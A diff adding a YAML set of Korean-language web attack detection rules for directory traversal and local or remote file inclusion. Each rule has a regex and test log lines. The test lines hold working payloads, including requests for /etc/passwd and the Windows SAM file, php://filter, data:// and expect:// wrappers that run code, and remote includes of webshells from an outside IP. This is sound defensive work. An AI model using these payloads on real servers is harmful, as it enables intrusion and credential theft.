@@ -1,0 +1,305 @@
+# 웹 공격: 경로 조작(디렉터리 트래버설) 및 파일 포함(LFI/RFI)
+# SelS 자체 작성 규칙 (공개된 공격 기법 설명을 바탕으로 직접 작성)
+area: web-attack
+defaults:
+  logsource: {category: webserver}
+  tags: [attack.initial_access, attack.t1190, attack.discovery, attack.t1083]
+rules:
+- key: wa-traversal-dotdot-slash
+  title: ../ 를 여러 번 써서 상위 폴더로 올라가는 경로 조작
+  description: 파일 이름 파라미터에 ../../ 를 반복해 웹 폴더 밖의 시스템 파일을 읽으려는 디렉터리 트래버설 시도.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(\.\./){3,}|(^|[=/])(\.\./){2,}[\w.-]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download?file=../../../../etc/hosts HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?f=..%2f..%2fconfig.php HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/../index.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /static/css/main.css HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-dotdot-backslash
+  title: ..\ (역슬래시) 경로 조작으로 윈도우 서버 파일 접근
+  description: 윈도우 서버를 노려 ..\..\ 처럼 역슬래시로 상위 폴더로 올라가려는 경로 조작 시도.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(\.\.\\){2,}'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download?file=..\..\..\windows\win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view?p=..%5c..%5cweb.config HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view?p=C%3A%5CUsers%5Cpublic%5Creport.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-url-encoded
+  title: URL 인코딩한 점·슬래시(%2e%2e%2f)로 숨긴 경로 조작
+  description: ../ 를 %2e%2e%2f 같은 인코딩으로 바꿔 보안 필터를 피하려는 경로 조작. 정상 요청에는 이렇게 인코딩된 점이 거의 없다.
+  level: high
+  detection:
+    sel: {c-uri-raw|re: '(?i)(%2e%2e(%2f|%5c|/|\\)|\.\.%2f|\.\.%5c|%2e\.(/|%2f)|\.%2e(/|%2f))'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /static/%2e%2e/%2e%2e/%2e%2e/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?f=..%2F..%2F..%2Fapp.conf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/v1.2/index.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?f=report%202026.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-double-encoded
+  title: 이중 URL 인코딩(%252e, %252f)으로 숨긴 경로 조작
+  description: '%252e%252e%252f 처럼 두 번 인코딩해 한 번만 해석하는 필터를 통과하려는 경로 조작 시도.'
+  level: high
+  detection:
+    sel: {c-uri-raw|re: '(?i)%25(2e|2f|5c)(%25(2e|2f|5c)|\.|/)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?f=%252e%252e%252f%252e%252e%252fetc%252fpasswd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /promo?discount=%2520%EC%84%B8%EC%9D%BC HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=100%25 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-overlong-utf8
+  title: UTF-8 과잉 인코딩(%c0%ae 등)을 이용한 필터 우회
+  description: 점(.)이나 슬래시(/)를 %c0%ae, %c0%af 같은 비정상 UTF-8 로 표현해 오래된 서버의 검사를 피하는 기법.
+  level: high
+  detection:
+    sel: {c-uri-raw|re: '(?i)%c0%(ae|af|2e|2f|5c)|%c1%(9c|1c|af|pc)|%e0%80%(ae|af)|%f0%80%80%(ae|af)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /scripts/%c0%ae%c0%ae/%c0%ae%c0%ae/windows/win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a/%c1%9c../etc HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%EC%BB%A4%ED%94%BC HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=caf%C3%A9 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-unicode-u-encoding
+  title: '%u 유니코드 인코딩으로 숨긴 점·슬래시'
+  description: '%u002e, %u2215 처럼 IIS 식 유니코드 표기로 점과 슬래시를 숨겨 경로 검사를 우회하려는 시도.'
+  level: medium
+  detection:
+    sel: {c-uri-raw|re: '(?i)%u(002e|002f|005c|2215|2216|ff0e|ff0f|2044|fe68)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?f=%u002e%u002e%u2215windows%u2215win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=%uC548%uB155 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?s=menu HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-traversal-tomcat-semicolon
+  title: ..;/ 경로 정규화 차이를 이용한 접근 제어 우회
+  description: /..;/ 처럼 세미콜론을 섞어, 앞단 프록시와 자바 서버의 경로 해석 차이로 관리자 경로 제한을 피하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '/\.\.;[^/]*/|/;[\w=]*/\.\./'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app/..;/manager/html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /public/..;/admin/users HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app/page;jsessionid=ABCDEF123/view HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item;v=2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-etc-passwd
+  title: 리눅스 계정 파일(/etc/passwd) 읽기 시도
+  description: 파라미터로 /etc/passwd 를 요청해 파일 읽기 취약점(LFI)이 있는지 확인하는 가장 흔한 시도.
+  level: high
+  tags: &id001 [attack.collection, attack.t1005]
+  detection:
+    sel: {c-uri|re: '(?i)(/|\\|=)etc[/\\]+(passwd|shadow|gshadow|master\.passwd|security/passwd)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=../../../../etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=/etc/shadow%00 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/linux/etc-passwd-format.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /help?q=passwd+%EB%B3%80%EA%B2%BD HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-proc-self
+  title: 리눅스 /proc/self 정보 파일 읽기 시도
+  description: /proc/self/environ, cmdline, maps 를 읽어 환경 변수 속 비밀값·실행 정보를 빼내거나 로그 주입 공격에 이용하려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)/proc/(self|\d+|thread-self)/(environ|cmdline|maps|status|fd/\d+|mounts|cwd|root|exe)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view.php?file=../../../proc/self/environ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /?page=/proc/self/fd/2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/proc-filesystem.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/process/self HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-windows-ini
+  title: 윈도우 시스템 설정 파일(win.ini, boot.ini) 읽기 시도
+  description: win.ini, system.ini, boot.ini 처럼 모든 윈도우에 있는 파일을 읽어 파일 읽기 취약점을 확인하려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)(^|[/\\=:])(win|system|boot)\.ini\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=..\..\..\windows\win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=c:/boot.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/winter.ini.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /files/win.inis.txt HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-windows-sensitive
+  title: 윈도우 계정 DB(SAM)·hosts 등 민감 시스템 파일 접근
+  description: windows/system32/config/sam, repair/sam, drivers/etc/hosts 같은 윈도우 시스템 파일을 웹으로 읽어 내려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)(windows|winnt)[\\/]+(system32[\\/]+config[\\/]+(sam|system|security)|repair[\\/]+(sam|system)|system32[\\/]+drivers[\\/]+etc[\\/]+hosts|panther[\\/]+unattend\.xml)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=..\..\windows\system32\config\sam HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?f=c:/windows/panther/unattend.xml HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /support/windows/system32-errors.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-log-poisoning
+  title: 웹서버 로그 파일 포함(로그 오염 공격) 시도
+  description: 파일 포함 취약점으로 웹서버 접근·오류 로그를 읽어 들이는 시도. 로그에 미리 심은 PHP 코드를 실행시키는 공격에 쓰인다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)(=|\.\./)\S*var/log/(apache2?|httpd|nginx|lighttpd)?/?(access|error)[._-]?log|(=|\.\./)\S*/var/log/(auth\.log|secure|messages|syslog|mail\.log)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=../../../../var/log/apache2/access.log&c=id HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?inc=/var/log/nginx/error.log HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/var-log-guide.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /blog?tag=log HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-php-filter
+  title: php://filter 로 소스코드를 base64 로 빼내는 시도
+  description: php://filter/convert.base64-encode/resource=... 로 PHP 소스를 실행 없이 그대로 받아 DB 비밀번호 등을 훔치려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)php://filter'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=php://filter/convert.base64-encode/resource=config HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=php+filter+functions HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=php%3A+filter HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-php-input
+  title: php://input 으로 요청 본문 코드를 실행시키는 시도
+  description: 파일 포함 파라미터에 php://input 을 넣고 본문에 PHP 코드를 보내 서버에서 실행시키려는 원격 코드 실행 시도.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)=\s*php://(input|stdin|fd/0)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "POST /index.php?page=php://input HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/php-input-stream.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-data-wrapper
+  title: data:// 래퍼로 코드를 직접 넣는 파일 포함 공격
+  description: data://text/plain;base64,... 형태로 PHP 코드를 주소 안에 담아 include 하게 만드는 원격 코드 실행 시도.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)=\s*data:(//)?\s*(text/plain|application/x-httpd-php|text/x-php)?\s*[;,]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOz8%2b HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?file=data:,%3C?php%20phpinfo();?%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img?src=data:image/png;base64,iVBORw0 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/data?type=text/plain HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-expect-wrapper
+  title: expect:// 래퍼로 명령을 실행하는 시도
+  description: PHP expect 확장이 켜진 서버에서 expect://id 처럼 파일 포함 파라미터로 운영체제 명령을 실행하려는 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059.004]
+  detection:
+    sel: {c-uri|re: '(?i)expect://'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=expect://id HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /faq?q=what+to+expect HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-archive-wrapper
+  title: zip:// / phar:// 압축 래퍼를 이용한 파일 포함 공격
+  description: 업로드한 압축 파일 안의 PHP 코드를 zip://, phar:// 래퍼로 불러 실행하려는 시도. phar 는 역직렬화 공격에도 쓰인다.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(?i)(=|\()\s*(zip|phar|compress\.zlib|compress\.bzip2|glob|rar|ogg|ssh2\.\w+)://'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=zip://uploads/avatar.jpg%23shell HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view.php?f=phar://./uploads/a.gif/x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download/archive.zip HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=zip+file+format HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-rfi-remote-include
+  title: 파일 포함 파라미터에 외부 URL 을 넣는 원격 파일 포함(RFI)
+  description: page=, include=, file= 같은 파라미터에 http://공격자서버/shell.txt 를 넣어 외부 코드를 불러 실행시키려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059]
+  detection:
+    sel: {cs-uri-query|re: '(?i)(^|&)(file|page|include|inc|path|template|tpl|module|mod|doc|document|folder|style|lang|language|conf|config|load|view|content|layout|dir|root|basepath|class)=\s*(https?|ftps?|smb)://[^&]*(\.(txt|php\d?|inc|gif|jpg|png)\b|\?|%00|$)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /index.php?page=http://198.51.100.9/shell.txt? HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /main.php?inc=https://198.51.100.9/c99.txt%00 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /share?url=https://example.com/news/1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view?doc=report-2026.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-null-byte
+  title: 널 바이트(%00)로 파일 확장자 검사를 끊는 시도
+  description: file=../../etc/passwd%00.jpg 처럼 %00 을 넣어 뒤에 붙는 확장자를 무시하게 만드는 오래된 우회 기법.
+  level: medium
+  detection:
+    sel: {c-uri-raw|re: '(?i)%00(\.\w{1,5})?($|&|%|\?|/)|%2500'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=../../etc/passwd%00.jpg HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /img.php?f=shell.php%00 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /d?file=report2026.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /product?code=A1%2000 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-absolute-system-path
+  title: 파일 파라미터에 시스템 절대 경로를 직접 넣는 시도
+  description: file=, path= 같은 파라미터에 /etc/, /root/, C:\Windows 같은 절대 경로를 넣어 임의 파일을 읽으려는 시도.
+  level: medium
+  tags: *id001
+  detection:
+    sel: {cs-uri-query|re: '(?i)(^|&)[\w.-]*(file|path|page|filename|doc|template|include|load|download|src|name)[\w.-]*=\s*(/(etc|proc|root|var|usr|home|boot|sys|opt)/|[a-z]:[\\/]+(windows|winnt|boot|inetpub|users|programdata)|\\\\)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download?filename=/root/.bash_history HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /export?path=C:\inetpub\wwwroot\web.config HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download?filename=report.pdf HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /files?path=docs/2026/plan.hwp HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-lfi-java-webinf
+  title: 자바 웹앱 설정 폴더(WEB-INF, META-INF) 접근
+  description: 원래 외부에서 볼 수 없는 WEB-INF/web.xml, classes 폴더 등을 읽어 설정·소스·비밀번호를 빼내려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(?i)/(web-inf|meta-inf)[/\\]+(web\.xml|classes|lib|applicationcontext\.xml|[\w-]+\.(xml|properties|jar|class)|manifest\.mf)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app/WEB-INF/web.xml HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /download?file=../WEB-INF/classes/db.properties HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /app/web-info/about.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=web-inf+structure HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
